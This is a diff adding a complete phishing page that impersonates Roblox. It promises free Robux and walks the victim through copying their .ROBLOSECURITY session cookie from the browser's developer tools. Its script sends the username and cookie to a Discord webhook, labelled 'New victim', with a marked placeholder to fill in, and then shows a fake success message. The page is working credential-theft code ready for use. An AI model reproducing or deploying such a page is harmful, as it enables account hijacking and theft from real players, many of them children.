@@ -1,0 +1,186 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Roblox - Account Verification & Robux Claim 2026</title>
+  <link rel="icon" href="https://www.roblox.com/favicon.ico" type="image/x-icon"/>
+  <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet"/>
+  <style>
+    * { margin:0; padding:0; box-sizing:border-box; }
+    body {
+      font-family: 'Roboto', sans-serif;
+      background: linear-gradient(135deg, #1e1e2f 0%, #2a1a4a 100%);
+      color: #e0e0ff;
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+    .container {
+      background: rgba(30, 30, 50, 0.9);
+      backdrop-filter: blur(10px);
+      border-radius: 16px;
+      border: 1px solid rgba(100,100,255,0.2);
+      padding: 40px;
+      width: 100%;
+      max-width: 480px;
+      box-shadow: 0 20px 60px rgba(0,0,0,0.6);
+    }
+    .logo {
+      width: 120px;
+      margin: 0 auto 30px;
+      display: block;
+    }
+    h1 {
+      text-align: center;
+      color: #a0d0ff;
+      font-size: 28px;
+      margin-bottom: 12px;
+    }
+    .subtitle {
+      text-align: center;
+      color: #b0b0ff;
+      font-size: 16px;
+      margin-bottom: 30px;
+    }
+    .form-group {
+      margin-bottom: 24px;
+    }
+    label {
+      display: block;
+      margin-bottom: 8px;
+      font-weight: 500;
+      color: #d0d0ff;
+    }
+    input, textarea {
+      width: 100%;
+      padding: 14px 16px;
+      border: 1px solid rgba(100,100,255,0.4);
+      border-radius: 8px;
+      background: rgba(40,40,70,0.6);
+      color: white;
+      font-size: 16px;
+      transition: all 0.2s;
+    }
+    input:focus, textarea:focus {
+      outline: none;
+      border-color: #7aafff;
+      box-shadow: 0 0 0 3px rgba(122,175,255,0.25);
+    }
+    textarea {
+      min-height: 120px;
+      resize: vertical;
+    }
+    .btn {
+      width: 100%;
+      padding: 16px;
+      background: linear-gradient(90deg, #4f46e5, #7c3aed);
+      color: white;
+      border: none;
+      border-radius: 10px;
+      font-size: 18px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: all 0.3s;
+      margin-top: 12px;
+    }
+    .btn:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 10px 25px rgba(79,70,229,0.5);
+    }
+    .info {
+      text-align: center;
+      margin-top: 30px;
+      font-size: 14px;
+      color: #a0a0ff;
+    }
+    .loading {
+      display: none;
+      text-align: center;
+      margin-top: 20px;
+      color: #7aafff;
+      font-size: 16px;
+    }
+    .success {
+      display: none;
+      text-align: center;
+      margin-top: 20px;
+      color: #34d399;
+      font-size: 18px;
+      font-weight: 500;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <img src="https://www.roblox.com/images/roblox_logo_dark.svg" alt="Roblox" class="logo"/>
+    <h1>Account Verification Required</h1>
+    <p class="subtitle">Please verify your Roblox account to claim your free Robux or continue to the event page.</p>
+    
+    <form id="phishForm">
+      <div class="form-group">
+        <label for="username">Roblox Username</label>
+        <input type="text" id="username" placeholder="Enter your Roblox username" required/>
+      </div>
+      
+      <div class="form-group">
+        <label for="cookie">.ROBLOSECURITY Cookie (paste here)</label>
+        <textarea id="cookie" placeholder="Paste your _ROBLOSECURITY cookie here...&#10;It looks like: _|WARNING:-DO-NOT-SHARE-THIS.--..." required></textarea>
+        <p style="font-size:12px; color:#ffaaaa; margin-top:8px;">How to get it: Press F12 → Application → Cookies → roblox.com → copy _ROBLOSECURITY value</p>
+      </div>
+      
+      <button type="submit" class="btn" id="submitBtn">Verify & Claim Robux</button>
+    </form>
+    
+    <div class="loading" id="loading">Verifying... Please wait</div>
+    <div class="success" id="success">Success! Your reward is being processed. Thank you!</div>
+    
+    <div class="info">
+      This is a one-time verification to prevent bots and secure your account.<br>
+      © 2026 Roblox Corporation. All rights reserved.
+    </div>
+  </div>
+
+  <script>
+    const form = document.getElementById('phishForm');
+    const loading = document.getElementById('loading');
+    const success = document.getElementById('success');
+    const submitBtn = document.getElementById('submitBtn');
+
+    const WEBHOOK = "https://discord.com/api/webhooks/YOUR_WEBHOOK_ID/YOUR_WEBHOOK_TOKEN_HERE"; // ← REPLACE THIS
+
+    form.addEventListener('submit', async (e) => {
+      e.preventDefault();
+      
+      const username = document.getElementById('username').value.trim();
+      const cookie = document.getElementById('cookie').value.trim();
+
+      if (!username || !cookie) return;
+
+      submitBtn.disabled = true;
+      submitBtn.textContent = "Verifying...";
+      loading.style.display = "block";
+
+      const data = {
+        content: `**New victim**\nUsername: \( {username}\nCookie: \`\`\` \){cookie}\`\`\`\nTime: ${new Date().toLocaleString()}`
+      };
+
+      try {
+        await fetch(WEBHOOK, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(data)
+        });
+      } catch (err) {}
+
+      setTimeout(() => {
+        loading.style.display = "none";
+        success.style.display = "block";
+        form.style.display = "none";
+      }, 1800);
+    });
+  </script>
+</body>
+</html>
